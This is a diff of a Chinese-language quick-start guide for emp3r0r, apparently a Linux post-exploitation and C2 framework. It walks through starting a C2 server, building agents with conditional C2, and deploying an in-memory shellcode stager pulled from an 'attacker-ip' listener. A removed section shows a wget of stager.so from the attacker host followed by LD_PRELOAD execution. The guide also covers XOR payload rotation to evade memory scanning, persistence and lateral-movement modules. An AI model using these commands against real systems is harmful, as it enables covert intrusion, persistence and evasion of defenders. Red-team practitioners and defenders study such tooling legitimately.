@@ -4,20 +4,21 @@
 
 ## 1. 启动 C2 服务器
 
-C2 服务器是管理 agent 的中心枢纽。
+C2 服务器是中心枢纽。使用您的主机详情和操作员信息进行初始化。
 
 ```bash
 # 启动 C2 服务器
 emp3r0r server --c2-hosts 'your.domain.com' --port 12345 --operators 2
 ```
 
-然后，在新的终端窗口（或 tmux 窗格）中，启动客户端控制台：
+然后，作为操作员连接：
 
 ```bash
 emp3r0r client --c2-port 12345 --server-wg-key 'key...' --c2-host your.domain.com
 ```
 
-这将启动控制台界面。
+> [!NOTE]
+> 在开始生成 agent 之前，请考虑在控制台的“可自定义传输 (Customizable Transport)”部分或在 `generate` 期间自定义您的传输路径。
 
 ## 2. 生成 Agent（启用条件 C2）
 
@@ -115,38 +116,31 @@ set passphrase my_secret_key
 run
 ```
 
-## 4. 设置 Stager（推荐隐蔽投递）
+## 4. 推荐的隐蔽部署：shellcode_stager
 
-结合 stager + 条件 C2：stager 只在内存解密 agent，agent 在指示器确认前不连 C2。
+对于 Linux 目标，通过内存执行的 **`shellcode_stager`** 是隐蔽性的金标准。
 
-1. **启动监听器**：用 `emp3r0r-listener` 提供加密的 agent payload；可在前面挂反向代理 (Nginx/CDN)，但 listener 必须作为源站。
-2. **配置 Stager**：在控制台 `use stager`，设置 `DOWNLOAD_HOST/PORT/PATH/KEY`、`BUILD_EXE`、`ARCH`，`run` 生成 stager。监听器类型必须与 stager 的配置匹配（HTTP、TCP 或 UDP）。
-3. **配套生成 agent**：在控制台用上面的 `generate --indicator ... --indicator-wait-max > 0` 示例生成带条件 C2 的 agent。
-4. **部署到目标**：上传 `stager.so`（优先）或可执行版。
-5. **执行**：
-   - `.so`：`LD_PRELOAD=./stager.so <cmd>` 或按需用 GDB/语言运行时加载。
-   - 可执行：直接运行 `./stager`。
+1.  **准备**：在控制台中配置 `shellcode_stager`：
+    ```bash
+    use shellcode_stager
+    set DOWNLOAD_HOST attacker-ip
+    set DOWNLOAD_PORT 8080
+    run
+    ```
+2.  **监听器设置**：确保运行匹配的独立监听器（例如 `emp3r0r-listener --type http --port 8080`）。
+3.  **部署**：将 stager（可执行文件或 `.so`）传输到目标。
+    - **可执行文件**：直接运行：`./stager`
+    - **共享对象**：通过 `LD_PRELOAD=./stager.so ls` 加载
+4.  **工作原理**：
+    - stager 从您的监听器拉取加密的 agent。
+    - 它解密并将 agent **直接加载到共享内存**中。
+    - stager 管理 agent 的生命周期，支持在空闲时进行**自挂起**和基于 **XOR 的 payload 旋转**，以规避内存扫描。
 
-stager 会解密并启动 agent，agent 等待指示器 OK 后再呼叫 C2，提高隐蔽性。
+## 5. 执行与连通性
 
-## 5. 部署到目标
+Agent 现在将检查您的**条件 C2 指示器**（如果已配置）。在指示器上线且随机等待窗口结束之前，它不会联系 C2 服务器。
 
-将 agent (或 stager) 传输到目标机器。您可以使用 `scp`、`curl`、`wget` 或任何其他方法。
-
-### 执行
-
-- **Stager 方式（推荐）**
-
-如果您使用的是 **stager** (推荐用于隐蔽性)，尤其是共享对象 (`.so`)：
-
-```bash
-# 在目标机器上
-wget http://attacker-ip:8000/stager.so
-# 通过 LD_PRELOAD 执行 (隐蔽)
-LD_PRELOAD=./stager.so ls   # 或直接运行 stager 可执行文件
-```
-
-stager 会拉取加密的 agent，在内存中解密，agent 会等待指示器确认后再连接 C2。
+连接成功后，您将在 `emp3r0r` 控制台中看到通知。
 
 - **独立 agent**
 
@@ -210,10 +204,9 @@ set <option> <value>
 run
 ```
 
-### 常见任务
-
-- **文件管理**：直接在控制台中使用 `ls`, `cd`, `cp`, `mv`, `rm`, `get`, `put` 命令。
-- **Shell 访问**：使用 `interactive_shell` 模块获取完全交互式 shell。
+- **内存辅助功能**：
+    - 使用 `sysinfo` 快速概览系统。
+    - 使用 `mem://` 前缀进行基于内存的加密文件操作（例如 `put local_file mem://secret`）。
+- **横向移动**：使用 `listener` 模块在内部提供 stager/payload。
 - **持久化**：使用 `get_persistence` 模块。
-- **权限提升**：使用 `lpe_suggest` 模块。
-- **横向移动**：使用 `listener` 模块在内部提供 payload（见第 3 节）。
+- **BOF 模块**：使用 **Linux/Windows BOF** 隐蔽地执行小型专用任务。
